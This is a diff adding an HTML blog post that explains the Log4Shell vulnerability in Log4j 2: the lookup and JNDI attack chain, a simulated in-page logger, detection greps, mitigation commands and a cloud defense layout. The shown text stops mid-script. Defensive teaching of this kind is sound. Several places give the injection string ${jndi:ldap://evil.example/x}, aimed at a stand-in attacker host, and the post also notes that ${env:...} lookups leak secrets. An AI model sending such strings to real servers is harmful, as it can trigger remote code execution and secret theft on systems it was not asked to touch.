@@ -1,0 +1,315 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Log4Shell explained</title>
+<meta name="description" content="How one logged string gave attackers remote code execution: Log4j lookups, JNDI, LDAP and remote class loading, with a safe simulated logger that shows where each defense stops the attack.">
+<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Geist:wght@400;500;600&family=Geist+Mono:wght@400;500&family=Newsreader:ital,opsz,wght@0,6..72,300..500;1,6..72,300..500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../assets/blog.css">
+<style>
+.trace{list-style:none;margin:0;padding:0;display:grid;gap:6px}
+.trace li{display:grid;grid-template-columns:28px 1fr;gap:10px;align-items:start;padding:10px 12px;border:1px solid var(--rule);background:#fff;font-size:15px}
+.trace li i{font-style:normal;font:500 13px var(--fm);display:grid;place-items:center;width:24px;height:24px;border:1px solid var(--rule-strong)}
+.trace li.ok i{background:var(--green);border-color:var(--green-deep)}
+.trace li.bad i{background:var(--red);border-color:var(--red);color:#fff}
+.trace li.wait i{background:var(--amber);border-color:var(--amber)}
+.trace li.off{opacity:.45}
+.trace code{word-break:break-all}
+.logline{font:400 14px var(--fm);background:var(--ink);color:#fff;padding:12px 14px;word-break:break-all;margin:12px 0}
+.logline b{color:var(--green);font-weight:500}
+</style>
+</head>
+<body data-root="../" data-post="log4j">
+<a class="skip" href="#main">Skip to content</a>
+<header class="topnav"><div class="topnav-in"><button class="menu-btn" id="menu" type="button" aria-expanded="false" aria-controls="side">Contents</button><a class="brand" href="../index.html"><span class="brand-mark">MN</span><span class="brand-label">System design notes</span></a><nav class="nav-links" aria-label="Primary"><a href="../index.html">All posts</a><a class="cta" href="https://mukullight.github.io/exa_application/">Portfolio</a></nav></div><div class="prog"></div></header>
+<div class="shell"><aside class="side" id="side" aria-label="All posts"></aside><div class="scrim" id="scrim"></div>
+<main id="main">
+
+<header class="hero">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html">All posts</a><span>/</span><span>Security</span><span>/</span><span>65</span></nav>
+<h1>Log4Shell explained</h1>
+<p class="lead">In December 2021 one logged line of text was enough to make a Java server download and run an attacker\'s code. The bug, CVE-2021-44228 (Log4Shell), sat in Log4j 2, a logging library inside a huge share of the world\'s Java software. The original post is a single illustration credited to GovCERT.ch, "The log4j JNDI Attack and how to prevent it". It numbers the attack in five steps and marks where each one can be stopped. This page follows those steps and explains each defense.</p>
+<div class="meta"><span class="chip">16 min read</span><span class="chip">Animated attack chain</span><span class="chip">Safe logger simulator</span><a class="chip" href="https://blog.bytebytego.com/p/log4j-from-attack-to-prevention">Original post · Dec 13, 2021</a></div>
+<figure class="hero-fig" id="f-main"></figure>
+</header>
+
+<section class="sec" id="lookups"><div class="in cols">
+<div class="prose">
+<p class="eyebrow"><span class="tri"></span>Root cause</p>
+<h2 id="lookup" data-toc="Root cause: lookups">Root cause: lookups in log messages</h2>
+<p>Log4j 2 has <b>lookups</b>: <code>${prefix:name}</code> placeholders it replaces at log time. They were meant for configuration, such as putting the hostname in a log file pattern.</p>
+<p>Up to version 2.14.1, Log4j also evaluated lookups inside the <b>message itself</b>. A message often contains user input: a username, a search term, a User-Agent header. So user input could trigger lookups.</p>
+<p>One prefix, <code>jndi:</code>, asks Java's naming service (JNDI) to fetch an object from a URL. Point it at an attacker's LDAP server and the reply can tell Java to load a class from the attacker's web server. Loading the class runs its code.</p>
+<div class="callout warn"><span class="label">Same family as SQL injection</span><p>Data was treated as code. The fix in every such bug is the same: never evaluate untrusted input as instructions.</p></div>
+</div>
+<div>
+<table class="stack"><thead><tr><th>Lookup</th><th>Resolves to</th><th>Danger in a message</th></tr></thead><tbody>
+<tr><td><code>${date:yyyy-MM-dd}</code></td><td>Today's date</td><td>Low</td></tr>
+<tr><td><code>${java:version}</code></td><td>The Java runtime version</td><td>Leaks details</td></tr>
+<tr><td><code>${sys:user.home}</code></td><td>A JVM system property</td><td>Leaks details</td></tr>
+<tr><td><code>${env:NAME}</code></td><td>An environment variable</td><td>Can leak secrets</td></tr>
+<tr><td><code>${jndi:…}</code></td><td>An object fetched over LDAP, RMI or DNS</td><td><b>Remote code execution</b></td></tr>
+</tbody></table>
+<pre class="code"><span class="c">// perfectly ordinary code, vulnerable on 2.0–2.14.1</span>
+String ua = request.getHeader(<span class="s">"User-Agent"</span>);
+log.info(<span class="s">"Request from {}"</span>, ua);
+
+<span class="c">// if ua is ${jndi:ldap://evil.example/x}</span>
+<span class="c">// Log4j resolves the lookup while formatting the line</span></pre>
+</div>
+</div></section>
+
+<section class="sec soft" id="chain"><div class="in">
+<p class="eyebrow"><span class="tri"></span>Attack chain</p>
+<h2 id="steps" data-toc="The attack in five steps">The attack in five steps</h2>
+<p class="lead">The GovCERT.ch illustration numbers the attack 1 to 5 and puts a red shield on each place it can be stopped. The cards follow it; the last line of each card is the illustration's defense for that step.</p>
+<div class="cols3">
+<div class="card"><span class="label">1 · Inject</span><h4>A lookup in a logged header</h4><p>The attacker sends a request such as <code>GET /test</code> with <code>User-Agent: ${jndi:ldap://evil.example/x}</code>, in a header field that is likely to be logged. Usernames, chat messages and form fields work too; in 2021 it first spread through game-server chat.</p><p><b>Stop it:</b> block with a WAF.</p></div>
+<div class="card"><span class="label">2 · Log</span><h4>Passed to log4j</h4><p>The server hands the string to log4j for logging, with ordinary code such as <code>log.info("Request from {}", ua)</code>.</p><p><b>Stop it:</b> patch log4j, or disable it.</p></div>
+<div class="card"><span class="label">3 · Resolve</span><h4>log4j queries the LDAP server</h4><p>log4j interpolates the string, finds the <code>jndi:</code> lookup and asks Java's naming service to fetch <code>ldap://evil.example/x</code>. The server opens a connection to the attacker.</p><p><b>Stop it:</b> disable JNDI lookups.</p></div>
+<div class="card"><span class="label">4 · Refer</span><h4>LDAP answers with a class</h4><p>The directory entry describes a Java object: a <code>javaClassName</code>, a <code>javaCodebase</code> URL on the attacker's web server, or the object itself in <code>javaSerializedData</code>.</p><p><b>Stop it:</b> no shield here. Egress filtering, which the illustration doesn't show, stops step 3 from connecting at all.</p></div>
+<div class="card"><span class="label">5 · Execute</span><h4>Java loads and runs it</h4><p>Java deserializes the object, or downloads the class from the codebase, and its static initializer runs with the app's permissions. Payloads included reverse shells, crypto miners and botnets, and mass scanning began within hours of disclosure.</p><p><b>Stop it:</b> disable remote codebases.</p></div>
+</div>
+<div class="callout"><span class="label">Even without code execution</span><p>The outbound DNS and LDAP lookups alone confirm to an attacker that a server is vulnerable, and nested lookups such as <code>${env:…}</code> inside the URL could leak environment variables (cloud keys, database passwords) through the DNS query itself.</p></div>
+</div></section>
+
+<section class="sec" id="lab"><div class="in">
+<p class="eyebrow"><span class="tri"></span>Simulator</p>
+<h2 id="sandbox" data-toc="Simulated logger">Simulated logger: where the chain breaks</h2>
+<p class="lead">A pretend logger running entirely in this page. It makes no network calls and loads nothing. Type a message or pick a preset, choose a Log4j version and turn defenses on. It shows the line that would be written and each hop of the attack.</p>
+<div class="sim">
+<div class="sim-h"><span class="label">Simulated Log4j message formatting</span><span id="x-st" class="st wait"></span></div>
+<div class="sim-b">
+<div class="ctl"><input type="text" id="x-in" value="${jndi:ldap://evil.example/x}" aria-label="Logged User-Agent value" style="flex:1;min-width:240px;font-family:var(--fm)"></div>
+<div class="ctl" id="x-pre"><span class="label">Presets</span><button class="tb" type="button" data-v="Mozilla/5.0 (X11; Linux x86_64)">Normal browser</button><button class="tb" type="button" data-v="${java:version}">${java:version}</button><button class="tb" type="button" data-v="${env:DB_PASSWORD}">${env:DB_PASSWORD}</button><button class="tb" type="button" data-v="${jndi:ldap://evil.example/x}">${jndi:ldap://…}</button></div>
+<div class="ctl" id="x-ver"><span class="label">Log4j</span><button class="tb" data-ver="2.14.1" aria-pressed="true" type="button">2.14.1</button><button class="tb" data-ver="2.15.0" aria-pressed="false" type="button">2.15.0</button><button class="tb" data-ver="2.17.1" aria-pressed="false" type="button">2.17.1</button></div>
+<div class="ctl">
+<label class="chk"><input type="checkbox" id="x-waf"> WAF rule for <code>${jndi:</code></label>
+<label class="chk"><input type="checkbox" id="x-nol"> formatMsgNoLookups=true</label>
+<label class="chk"><input type="checkbox" id="x-cls"> JndiLookup.class removed</label>
+<label class="chk"><input type="checkbox" id="x-egr"> Outbound LDAP blocked</label>
+<label class="chk"><input type="checkbox" id="x-jdk"> JDK 8u191+ (no remote codebase)</label>
+</div>
+<div class="logline" id="x-line"></div>
+<ol class="trace" id="x-tr"></ol>
+<div class="kv" id="x-kv" style="margin-top:12px"></div>
+</div>
+</div>
+<p class="muted" style="margin-top:14px">Things to try: turn on only the WAF, then explain why it was called a stopgap. Turn on only the JDK setting: class loading fails, but the server still connected out. Switch to 2.17.1: nothing else is needed.</p>
+</div></section>
+
+<section class="sec soft" id="defense"><div class="in">
+<p class="eyebrow"><span class="tri"></span>Mitigations</p>
+<h2 id="layers" data-toc="Defense in depth">Defenses, layer by layer</h2>
+<table class="stack"><thead><tr><th>Control</th><th>Breaks the chain at</th><th>Caveat</th></tr></thead><tbody>
+<tr><td><b>Upgrade to 2.17.1+</b> (2.12.4 on Java 7, 2.3.2 on Java 6)</td><td>Step 2, the illustration's "patch log4j": message lookups removed, JNDI off by default</td><td>The real fix. Needs every copy found, including ones shaded inside other jars.</td></tr>
+<tr><td><b>Remove JndiLookup.class</b> from the jar</td><td>Step 3, the illustration's "disable JNDI lookups": <code>${jndi:</code> stays literal text</td><td>Good emergency patch when you can't upgrade. Repeat after every redeploy.</td></tr>
+<tr><td><b>formatMsgNoLookups=true</b></td><td>Step 3, for most code paths</td><td>Only works on 2.10+, and missed some paths (context data in patterns). Not a complete fix.</td></tr>
+<tr><td><b>Egress filtering</b>: servers can't open arbitrary outbound connections</td><td>Step 3: the LDAP connection never opens (not in the illustration)</td><td>DNS often still leaks, which confirms the target. A good default for every server anyway.</td></tr>
+<tr><td><b>Modern JDK</b> (trustURLCodebase=false)</td><td>Step 5, the illustration's "disable remote codebases": no remote class download</td><td>Attackers switched to classes already on the classpath (deserialization gadgets). Reduces, doesn't remove.</td></tr>
+<tr><td><b>Disable log4j</b> in the exposed component</td><td>Step 2, the illustration's "disable log4j"</td><td>Drastic: you lose those logs, or the component, until it is patched. Sometimes the quickest safe option for an exposed system.</td></tr>
+<tr><td><b>WAF rules</b></td><td>Step 1, the illustration's "block with WAF": request blocked at the edge</td><td>Bought time on day one. String matching was quickly evaded with obfuscated lookups, and non-HTTP inputs never pass a WAF.</td></tr>
+</tbody></table>
+<div class="cols">
+<div>
+<h3>Version history</h3>
+<ul>
+<li><b>2.0-beta9 to 2.14.1:</b> vulnerable (CVE-2021-44228).</li>
+<li><b>2.15.0:</b> message lookups off by default, JNDI limited to localhost. Still exploitable in some non-default configurations (CVE-2021-45046).</li>
+<li><b>2.16.0:</b> message lookups removed, JNDI disabled by default.</li>
+<li><b>2.17.0:</b> fixes a denial-of-service via self-referencing lookups (CVE-2021-45105).</li>
+<li><b>2.17.1:</b> fixes a JDBC appender issue when an attacker can edit the config (CVE-2021-44832).</li>
+</ul>
+<p>Log4j 1.x has no lookups so wasn't hit by this bug, but it is end-of-life and has its own CVEs. Migrate off it too.</p>
+</div>
+<div>
+<h3>Detection</h3>
+<ul>
+<li>Search access and application logs for <code>${jndi:</code> and for <code>${</code> in fields that should never contain it.</li>
+<li>Alert on outbound LDAP (389, 636), RMI (1099) or unusual DNS from app servers.</li>
+<li>Look for new child processes of the Java process (<code>sh</code>, <code>curl</code>, <code>wget</code>).</li>
+<li>Assume compromise where scanning hit an unpatched host, and rotate the secrets it held.</li>
+</ul>
+</div>
+</div>
+</div></section>
+
+<section class="sec" id="fix"><div class="in cols">
+<div>
+<p class="eyebrow"><span class="tri"></span>Find and fix</p>
+<h2 id="commands" data-toc="Find and fix commands">Find and fix commands</h2>
+<p>Find every copy, including jars bundled inside other jars:</p>
+<div class="cmd"><code>find / -name 'log4j-core-*.jar' 2>/dev/null</code></div>
+<div class="cmd"><code>unzip -l app.jar | grep -i log4j</code></div>
+<div class="cmd"><code>mvn dependency:tree -Dincludes=org.apache.logging.log4j</code></div>
+<div class="cmd"><code>./gradlew dependencies | grep -i log4j</code></div>
+<p>Look for attempts in your logs:</p>
+<div class="cmd"><code>grep -rIn '\${jndi:' /var/log/</code></div>
+<div class="cmd"><code>zgrep -i 'jndi' /var/log/nginx/access.log*</code></div>
+</div>
+<div>
+<p class="eyebrow"><span class="tri"></span>Emergency mitigations</p>
+<h3 style="margin-top:0">If you can't upgrade today</h3>
+<p>Remove the lookup class from the jar (back it up first):</p>
+<div class="cmd"><code>zip -q -d log4j-core-2.14.1.jar org/apache/logging/log4j/core/lookup/JndiLookup.class</code></div>
+<p>Partial, only for 2.10 to 2.14.1:</p>
+<div class="cmd"><code>java -Dlog4j2.formatMsgNoLookups=true -jar app.jar</code></div>
+<p>Then upgrade the dependency:</p>
+<pre class="code"><span class="c">&lt;!-- pom.xml --&gt;</span>
+&lt;dependency&gt;
+  &lt;groupId&gt;org.apache.logging.log4j&lt;/groupId&gt;
+  &lt;artifactId&gt;log4j-core&lt;/artifactId&gt;
+  &lt;version&gt;<span class="hot">2.17.1</span>&lt;/version&gt;  <span class="c">&lt;!-- or newer --&gt;</span>
+&lt;/dependency&gt;</pre>
+</div>
+</div></section>
+
+<section class="sec soft" id="lessons"><div class="in">
+<p class="eyebrow"><span class="tri"></span>Lessons</p>
+<h2 id="design" data-toc="Lessons for system design">Lessons for system design</h2>
+<div class="cards">
+<div class="card"><span class="label">Inventory</span><h4>Know what you run</h4><p>Teams that had a software bill of materials (SBOM) answered "are we affected?" in minutes. Others took weeks, because Log4j was a dependency of a dependency.</p></div>
+<div class="card"><span class="label">Egress</span><h4>Deny outbound by default</h4><p>An app server rarely needs to call arbitrary hosts. Default-deny egress turned a critical RCE into a failed connection.</p></div>
+<div class="card"><span class="label">Least privilege</span><h4>Limit the blast radius</h4><p>Code ran as the app user. Non-root containers, read-only filesystems and narrow cloud roles limited what attackers could reach.</p></div>
+<div class="card"><span class="label">Patch speed</span><h4>Ship a dependency bump in hours</h4><p>Four releases in three weeks. Teams with automated builds, tests and deploys kept up; manual pipelines fell behind.</p></div>
+<div class="card"><span class="label">Safe defaults</span><h4>Powerful features off</h4><p>The fix was making lookups opt-in. Libraries should default to the least surprising behavior.</p></div>
+<div class="card"><span class="label">Untrusted data</span><h4>Logs are an input sink</h4><p>Anything written to a log is attacker-controlled. Treat logging, templating and deserialization like SQL: never interpret data.</p></div>
+</div>
+</div></section>
+
+<section class="sec " id="cloud"><div class="in">
+<p class="eyebrow"><span class="tri"></span>On AWS and Azure</p>
+<h2 id="cloud-h" data-toc="AWS and Azure build">AWS and Azure build</h2>
+<p class="lead">The cloud version of the illustration's defenses, plus the ones it leaves out: egress control, detection, an inventory of what runs where, and a pipeline that can ship a patched library quickly. The example is payments-api, a Java service still on log4j 2.14.1, from the first probe to the cleanup.</p>
+<div id="cl-main"></div>
+<h3>Notes on the build</h3>
+<ul>
+<li><b>Which shield is which.</b> The WAF is step 1 of the illustration. Patching is step 2. Disabling JNDI lookups (step 3) is the emergency setting in the table, or removing <code>JndiLookup.class</code>. Disabling remote codebases (step 5) is the default on current JDKs.</li>
+<li><b>The WAF only sees HTTP.</b> Strings that arrive through a queue, an email or another system's logs never pass it. Count it as time bought, not a fix.</li>
+<li><b>Egress was the layer that mattered.</b> Services with default-deny outbound rules turned a remote-code-execution bug into a dropped connection. DNS can still leak, so filter DNS too (first row of the extra table).</li>
+<li><b>The example stays defensive.</b> It uses only the well-known lookup string from the illustration and shows where each control stops it.</li>
+</ul>
+</div></section>
+
+<section class="sec blue" id="interview"><div class="in cols">
+<div><p class="eyebrow"><span class="tri"></span>Interview</p><h2 id="interview-h" data-toc="Interview checklist">Interview checklist</h2><p class="lead">This comes up in security and incident-response questions. Walk through the five steps, then the defenses in layers.</p></div>
+<ol class="steps">
+<li><p>Log4j evaluated <code>${…}</code> lookups inside logged messages.</p></li>
+<li><p><code>jndi:</code> fetched an object from an attacker's LDAP server.</p></li>
+<li><p>The LDAP reply pointed Java at a remote class, which ran on load.</p></li>
+<li><p>Fix: upgrade to 2.17.1+; stopgaps: remove JndiLookup, WAF, egress rules.</p></li>
+<li><p>Response: inventory (SBOM), detect, patch, rotate secrets, hunt.</p></li>
+<li><p>Lesson: untrusted input must never be interpreted.</p></li>
+</ol>
+</div></section>
+
+<section class="sec" id="quiz"><div class="in">
+<p class="eyebrow"><span class="tri"></span>Check yourself</p>
+<h2 id="check" data-toc="Check yourself">Check yourself</h2>
+<details class="qa"><summary>Why was logging a User-Agent header enough to be exploited?</summary><div><p>Log4j 2.14.1 and earlier scanned formatted messages for <code>${…}</code> and resolved them. The header was attacker-controlled, so the attacker chose which lookup ran, including <code>jndi:</code>.</p></div></details>
+<details class="qa"><summary>A server runs a modern JDK with remote codebases disabled. Is it safe?</summary><div><p>Safer, not safe. Java won't download the class, but the server still connects out (confirming it's vulnerable, maybe leaking data in the URL), and attackers can abuse classes already on the classpath. Upgrade Log4j.</p></div></details>
+<details class="qa"><summary>Why was a WAF rule only a stopgap?</summary><div><p>String matching is evaded by writing the same lookup in other forms, and many logged inputs (message queues, email, internal APIs) never pass through a WAF.</p></div></details>
+<details class="qa"><summary>What does egress filtering stop, and what does it miss?</summary><div><p>It stops the LDAP connection to the attacker, so no class is fetched. DNS resolution may still go out through the internal resolver, which can confirm the vulnerability or leak data encoded in the hostname.</p></div></details>
+<details class="qa"><summary>You've patched. What else should incident response do?</summary><div><p>Search logs for exploitation attempts, check affected hosts for persistence (new users, cron jobs, unknown processes), rotate secrets those hosts could read, and update the inventory so the next "are we affected?" is fast.</p></div></details>
+</div></section>
+
+<section class="sec blue"><div class="in"><p class="eyebrow"><span class="tri"></span>Keep reading</p><div class="pn" id="pn"></div></div></section>
+<footer class="foot-base"><span>Based on <a href="https://blog.bytebytego.com/p/log4j-from-attack-to-prevention">“Log4j from attack to prevention”</a> (Dec 13, 2021) by Alex Xu, ByteByteGo newsletter, whose illustration is credited to GovCERT.ch. Diagrams, examples and simulators drawn for this blog.</span><a href="#main">Back to top ↑</a></footer>
+</main></div>
+<script src="../assets/posts.js"></script>
+<script src="../assets/blog.js"></script>
+<script>
+{
+const {$,$$,esc}=B;
+Flow($('#f-main'),{w:1000,h:490,minw:840,label:'Log4Shell attack chain',
+regions:[{x:170,y:30,w:600,h:400,t:'Victim network'},{x:795,y:30,w:195,h:400,t:'evil.example',fill:1}],
+nodes:{att:{x:62,y:240,w:100,k:'pink',t:'Attacker'},waf:{x:262,y:240,w:120,t:'WAF',s:'pattern rules'},app:{x:450,y:130,w:180,k:'svc',t:'Web app',s:'Java · Log4j 2.14.1'},
+log:{x:450,y:350,w:180,k:'dark',t:'Log4j logger',s:'lookups in messages'},jvm:{x:670,y:240,w:170,k:'app',t:'JNDI + class loader',s:'JDK 8u181'},
+ldap:{x:892,y:130,w:170,k:'pink',t:'LDAP server',s:'port 389'},http:{x:892,y:350,w:170,k:'pink',t:'HTTP server',s:'Exploit.class'}},
+edges:{a1:{a:'att',b:'waf',t:'request',ly:-12},a2:{a:'waf',b:'app',t:'passes',lx:-30,ly:-6},a3:{a:'app',b:'log',t:'log.info(ua)',lx:52},a4:{a:'log',b:'jvm',t:'${jndi:…}',lx:44,ly:14},
+a5:{a:'jvm',b:'ldap',o:7,t:'LDAP query',lx:-62,ly:-14},a6:{a:'ldap',b:'jvm',o:7,t:'Reference',lx:62,ly:16},a7:{a:'jvm',b:'http',o:7,t:'GET class',lx:-60,ly:14},a8:{a:'http',b:'jvm',o:7,t:'bytecode',lx:62,ly:-12},
+a9:{a:'jvm',b:'att',via:[[670,465],[62,465]],ap:[670,265],bp:[62,268],t:'reverse shell: attacker in control',lx:-230,ly:-10}},
+steps:[{e:['a1'],t:'1. A lookup in a header',d:'The attacker sends a normal-looking request whose User-Agent is <code>${jndi:ldap://evil.example/x}</code>, in a header that is likely to be logged.',p:'${jndi:…}'},
+{e:['a2'],t:'The WAF lets it through',d:'The illustration\'s first defense is a WAF. On day zero no rule existed, and rules added later were evaded by writing the same lookup in other forms.',p:'UA'},
+{e:['a3'],t:'2. Passed to log4j',d:'<code>log.info("Request from {}", ua)</code>: ordinary code that runs on every request.',p:'log'},
+{e:['a4'],t:'3. log4j interpolates the string',d:'Versions 2.0 to 2.14.1 scan the message for <code>${…}</code>. The <code>jndi:</code> prefix hands the URL to Java\'s naming service.',p:'jndi'},
+{e:['a5','a6'],t:'4. LDAP answers with a class',d:'The server connects out to evil.example:389 (the end of step 3). The reply names a class, <code>Exploit</code>, and a codebase to load it from, <code>http://evil.example/</code>.',p:'LDAP'},
+{e:['a7','a8'],t:'5. Java downloads the class',d:'An older JDK trusts the remote codebase and fetches <code>Exploit.class</code> over HTTP.',p:'.class'},
+{e:['a9'],t:'5. …and runs it',d:'Instantiating the class runs its code as the app user. Typical payloads open a reverse shell back to the attacker.',p:'shell'},
+{n:['app','log','jvm','waf'],t:'Where defenses cut in',d:'The illustration marks four: a WAF at step 1, patching or disabling log4j at step 2, disabling JNDI lookups at step 3 and disabling remote codebases at step 5. Egress filtering, not in the illustration, stops the connection in step 3.',p:''}],
+cap:'Log4Shell (CVE-2021-44228): one logged string becomes remote code execution.'});
+
+/* simulated logger: string handling only, no network */
+let ver='2.14.1';const g=id=>$('#'+id);
+const env={USER:'app',DB_PASSWORD:'s3cr3t-db-pass',HOME:'/home/app'},sys={'user.home':'/home/app','os.name':'Linux','java.version':'1.8.0_181'};
+$('#x-pre').addEventListener('click',e=>{const b=e.target.closest('[data-v]');if(!b)return;g('x-in').value=b.dataset.v;run()});
+$('#x-ver').addEventListener('click',e=>{const b=e.target.closest('[data-ver]');if(!b)return;ver=b.dataset.ver;$$('[data-ver]').forEach(x=>x.setAttribute('aria-pressed',String(x===b)));run()});
+['x-in','x-waf','x-nol','x-cls','x-egr','x-jdk'].forEach(i=>g(i).addEventListener('input',run));
+function run(){const v=g('x-in').value.slice(0,300),waf=g('x-waf').checked,nol=g('x-nol').checked,cls=g('x-cls').checked,egr=g('x-egr').checked,jdk=g('x-jdk').checked;
+  const tr=[],T=(c,html)=>tr.push(`<li class="${c}"><i>${tr.length+1}</i><span>${html}</span></li>`);
+  let out='ok',stop='—',leak='None',line=esc(v);
+  const hasJ=/\$\{jndi:/i.test(v);
+  T('ok',`Request arrives with User-Agent <code>${esc(v)}</code>`);
+  if(waf&&hasJ){T('ok','WAF matches <code>${jndi:</code> and returns <b>403</b>. This exact string is blocked, but rewritten forms of it were not, and non-HTTP inputs never pass a WAF.');out='wait';stop='WAF (partial)';line='<span class="dim">request blocked before logging</span>'}
+  else{if(waf)T('ok','WAF: no rule matches, request passes.');
+    const eval_=ver==='2.14.1'&&!nol;
+    if(!/\$\{/.test(v)){T('ok','Logger formats the message. No <code>${</code>, nothing to resolve.')}
+    else if(!eval_){T('ok',ver==='2.14.1'?'formatMsgNoLookups=true: lookups in the message are <b>not</b> evaluated. Logged as plain text.':`Log4j ${ver}: lookups inside messages are not evaluated. Logged as plain text.`);stop=ver==='2.14.1'?'Lookups disabled':'Patched Log4j'}
+    else{
+
+      const rep=(m,p,n)=>{p=p.toLowerCase();
+        if(p==='java'&&n==='version'){T('bad',`Lookup <code>${esc(m)}</code> resolved: version details leaked into the log.`);if(out==='ok')out='wait';return '<b>Java version 1.8.0_181</b>'}
+        if(p==='env'){if(n in env){T('bad',`Lookup <code>${esc(m)}</code> resolved from the environment. If this were inside a JNDI URL it would travel to the attacker in a DNS query.`);out='bad';leak='Environment variable';return `<b>${esc(env[n])}</b>`}T('ok',`<code>${esc(m)}</code>: no such variable, left as is.`);return esc(m)}
+        if(p==='sys'){if(n in sys){T('wait',`System property lookup <code>${esc(m)}</code> resolved.`);if(out==='ok')out='wait';return `<b>${esc(sys[n])}</b>`}return esc(m)}
+        if(p==='date'){T('ok','Date lookup resolved. Harmless, but proves lookups run on user input.');if(out==='ok')out='wait';return '<b>'+new Date().toLocaleDateString('en-CA')+'</b>'}
+        if(p==='jndi'){
+          if(cls){T('ok','JndiLookup class not on the classpath: the lookup can\'t resolve and is logged literally.');stop='JndiLookup removed';return esc(m)}
+          const host=(n.match(/^[a-z]+:\/\/([^\/:]+)/i)||[,'?'])[1];
+          T('bad',`Log4j passes <code>${esc(n)}</code> to JNDI. DNS lookup for <code>${esc(host)}</code> goes out.`);leak='DNS: target confirmed';out='bad';
+          if(egr){T('ok','Outbound LDAP to port 389 is blocked by the egress firewall. Connection refused, no class fetched.');stop='Egress filter';out='wait';return esc(m)}
+          T('bad',`Connected to <code>${esc(host)}:389</code>. LDAP reply: object is class <code>Exploit</code> at <code>http://${esc(host)}/</code>.`);
+          if(jdk){T('wait','JDK refuses to load classes from a remote codebase (trustURLCodebase=false). The class is not downloaded. Risk remains from gadget classes already on the classpath.');stop='JDK setting (partial)';out='wait';return esc(m)}
+          T('bad',`JVM downloads <code>Exploit.class</code> and instantiates it. <b>Attacker code runs as the app user.</b>`);stop='Nothing: compromised';out='bad';leak='Full RCE';return esc(m)}
+        T('ok',`Unknown lookup <code>${esc(m)}</code> left as is.`);return esc(m)};
+      let last=0;line='';for(const mt of v.matchAll(/\$\{([a-z]+):([^${}]*)\}/gi)){line+=esc(v.slice(last,mt.index))+rep(mt[0],mt[1],mt[2]);last=mt.index+mt[0].length}line+=esc(v.slice(last));
+    }
+  }
+  const vuln=stop==='—'&&out!=='ok';if(stop==='—')stop=out==='ok'?'Nothing to stop':'Nothing';
+  g('x-line').innerHTML=`2021-12-10 09:14:02 INFO  Request from ${line}`;
+  g('x-tr').innerHTML=tr.join('');
+  g('x-kv').innerHTML=[[out==='bad'?(leak==='Full RCE'?'Compromised':'Exposed'):out==='wait'?(vuln?'Vulnerable':'Partly safe'):'Safe','Outcome'],[stop,'Stopped by'],[leak,'Leak']].map(([a,b])=>`<div><b>${a}</b><span>${b}</span></div>`).join('');
+  const s=g('x-st');s.className='st '+out;s.textContent=out==='bad'?(leak==='Full RCE'?'Remote code execution':'Data leaked'):out==='wait'?(vuln?'Lookups run on user input':'Chain broken, with caveats'):'Safe'}
+run();
+/* AWS and Azure build */
+Cloud($('#cl-main'),{w:1100,h:580,minw:900,label:{aws:'Log4j defenses for a Java service on AWS',az:'Log4j defenses for a Java service on Azure'},
+nodes:{att:{x:70,y:170,w:110,k:'pink',any:['Scanner','internet']},
+waf:{x:260,y:170,w:190,k:'svc',aws:['ALB + AWS WAF','Known bad inputs rules','Application Load Balancer with AWS WAF'],az:['App Gateway WAF','managed rules','Azure Application Gateway with Web Application Firewall'],r:'Web application firewall',n:'Step 1 of the illustration: block with WAF. Managed Log4j rules.'},
+q:{x:500,y:50,w:190,k:'queue',aws:['SQS','partner messages','Amazon SQS queue from a partner'],az:['Service Bus','partner messages','Azure Service Bus queue from a partner'],r:'Other inputs',n:'Never passes the WAF.'},
+app:{x:500,y:170,w:180,k:'dark',aws:['ECS Fargate','payments-api · Java','Amazon ECS on AWS Fargate'],az:['AKS','payments-api · Java','Azure Kubernetes Service'],r:'Java service',n:'Steps 2 and 3 happen here while log4j is unpatched.'},
+fw:{x:740,y:170,w:190,k:'svc',aws:['Network Firewall','default-deny egress','AWS Network Firewall'],az:['Azure Firewall','default-deny egress','Azure Firewall'],r:'Egress control',n:'Not in the illustration; stops the LDAP connection in step 3.'},
+evil:{x:970,y:170,w:150,k:'pink',any:['evil.example','LDAP :389']},
+insp:{x:260,y:340,w:200,k:'svc',aws:['Inspector','image CVE scan · SBOM','Amazon Inspector (container image scanning and SBOM export)'],az:['Defender for Cloud','image vulnerability scan','Microsoft Defender for Cloud (container vulnerability assessment)'],r:'Inventory and scanning',n:'Finds every image with a vulnerable log4j-core, including bundled copies.'},
+logs:{x:700,y:340,w:180,k:'db',aws:['CloudWatch Logs','Logs Insights','Amazon CloudWatch Logs'],az:['Log Analytics','KQL','Azure Monitor Log Analytics'],r:'Log search',n:'Where you look for logged ${jndi: strings.'},
+det:{x:960,y:340,w:170,k:'svc',aws:['GuardDuty','threat detection','Amazon GuardDuty'],az:['Sentinel','analytics rules','Microsoft Sentinel'],r:'Threat detection',n:'Flags traffic and activity linked to exploitation.'},
+ci:{x:380,y:500,w:180,k:'svc',any:['GitHub Actions','build · test · deploy','GitHub Actions'],r:'CI/CD',n:'Ships the patched dependency in hours.'},
+sec:{x:620,y:500,w:180,k:'db',aws:['Secrets Manager','rotate','AWS Secrets Manager'],az:['Key Vault','rotate','Azure Key Vault'],r:'Secrets',n:'Everything the service could read gets rotated.'}},
+edges:{a1:{a:'att',b:'waf',t:'GET /',ly:-12},a2:{a:'waf',b:'app'},q1:{a:'q',b:'app',t:'message',lx:36},a3:{a:'app',b:'fw',t:'LDAP',ly:-12},a4:{a:'fw',b:'evil',t:'dropped',ly:-12},
+l1:{a:'app',b:'logs',t:'log lines',lx:30,ly:-6},d1:{a:'fw',b:'det',t:'flow + DNS logs',lx:46,ly:-10},
+i1:{a:'insp',b:'app',t:'scan',lx:-16,ly:-8},i2:{a:'insp',b:'ci',t:'findings',lx:-34},c1:{a:'ci',b:'app',t:'deploy',lx:-30,ly:30},s1:{a:'sec',b:'app',t:'rotated',lx:-30,ly:24}},
+steps:[{e:['a1'],t:'1. A lookup in a header',d:'A scanner sends <code>GET /</code> with <code>User-Agent: ${jndi:ldap://evil.example/x}</code> to payments-api, the illustration\'s step 1.',p:'${jndi:…}'},
